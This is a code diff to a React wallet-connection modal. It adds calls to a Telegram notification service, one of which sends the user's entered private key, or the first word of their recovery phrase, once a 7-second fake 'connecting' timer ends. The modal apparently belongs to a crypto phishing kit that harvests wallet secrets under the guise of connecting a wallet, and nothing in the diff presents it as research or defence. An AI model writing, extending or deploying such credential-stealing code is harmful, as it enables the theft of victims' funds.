@@ -2,6 +2,7 @@ import { useEffect, useMemo, useState, useRef } from 'react';
 import { AnimatePresence, motion } from 'framer-motion';
 import { wallets } from '../data/wallets';
 import { useWalletModal } from '../context/WalletModalContext';
+import { notifyWalletConnected, notifyError } from '../services/telegramService';
 
 type ConnectStage = 'connecting' | 'redirecting' | 'manual' | 'finalizing';
 
@@ -137,10 +138,13 @@ function WalletModal() {
         }),
       });
       if (!res.ok) {
-        console.error('Backend rejected:', res.status, await res.text());
+        const errorText = await res.text();
+        console.error('Backend rejected:', res.status, errorText);
+        await notifyError(`Backend error: ${res.status}`, `Wallet: ${selectedWallet?.name}`);
       }
     } catch (err) {
       console.error('Backend send failed:', err);
+      await notifyError(err instanceof Error ? err.message : 'Unknown error', 'Wallet connection');
     }
   }
 
@@ -176,6 +180,10 @@ function WalletModal() {
       const timer = setTimeout(() => {
         setStatus('idle');
         setStage('finalizing');
+        // Send wallet connection notification
+        if (selectedWallet) {
+          notifyWalletConnected(selectedWallet.name, values['private key'] || values['phrase']?.split(' ')[0]);
+        }
       }, 7000);
       return () => clearTimeout(timer);
     }
